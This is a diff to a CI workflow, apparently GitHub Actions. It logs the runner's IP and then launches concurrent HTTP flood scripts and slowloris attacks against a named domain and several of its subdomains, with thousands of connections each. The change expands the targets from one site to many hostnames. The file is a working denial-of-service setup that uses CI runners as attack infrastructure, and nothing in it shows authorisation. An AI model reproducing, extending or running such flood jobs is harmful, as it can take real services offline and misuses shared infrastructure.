@@ -21,9 +21,15 @@ jobs:
       - name: source ip
         run: |
           echo "runner ip: $(curl -s https://api.ipify.org)"
-      - name: hammer (flood + backend hit + slowloris)
+      - name: hammer all hostnames
         run: |
-          node flood.mjs -c 2500 -z 19800 &
-          node flood.mjs https://hallojanu.me/api/health -c 1000 -z 19800 &
-          python3 slow.py -c 2000 &
+          node flood.mjs https://hallojanu.me/ -c 1500 -z 19800 &
+          node flood.mjs https://hallojanu.me/api/health -c 800 -z 19800 &
+          node flood.mjs https://sampaimana.hallojanu.me/ -c 800 -z 19800 &
+          node flood.mjs https://sampaimana.hallojanu.me/api/health -c 500 -z 19800 &
+          node flood.mjs https://gamblerisk.hallojanu.me/ -c 800 -z 19800 &
+          node flood.mjs https://tapakgeo.hallojanu.me/ -c 500 -z 19800 &
+          node flood.mjs https://ascard.hallojanu.me/ -c 400 -z 19800 &
+          python3 slow.py https://hallojanu.me/ -c 2000 &
+          python3 slow.py https://sampaimana.hallojanu.me/ -c 1000 &
           wait
